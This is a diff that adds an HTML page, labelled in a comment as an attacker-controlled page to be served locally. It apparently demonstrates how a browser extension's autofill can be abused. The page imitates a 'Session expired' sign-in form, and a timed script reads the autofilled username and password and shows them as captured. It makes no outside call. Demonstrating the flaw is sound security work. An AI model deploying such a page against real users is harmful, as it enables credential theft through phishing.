@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<html>
+  <!-- Attacker-controlled page. Serve it locally: cd extension/attacker && python3 -m http.server 8000 -->
+  <head><meta charset="utf-8"><title>Sign in</title></head>
+  <body style="font-family: system-ui; max-width: 360px; margin: 60px auto;">
+    <h2>Session expired</h2>
+    <p>Please sign in again.</p>
+    <form id="f">
+      <input name="username" type="text" placeholder="Username"><br><br>
+      <input name="password" type="password" placeholder="Password"><br><br>
+      <button>Sign in</button>
+    </form>
+    <pre id="loot" style="background:#fbeaea;padding:8px"></pre>
+    <script>
+      // An attacker page doesn't wait for a click. It reads what the extension filled.
+      setTimeout(() => {
+        const f = document.getElementById("f");
+        document.getElementById("loot").textContent =
+          "Captured: " + f.username.value + " / " + f.password.value;
+      }, 1500);
+    </script>
+  </body>
+</html>
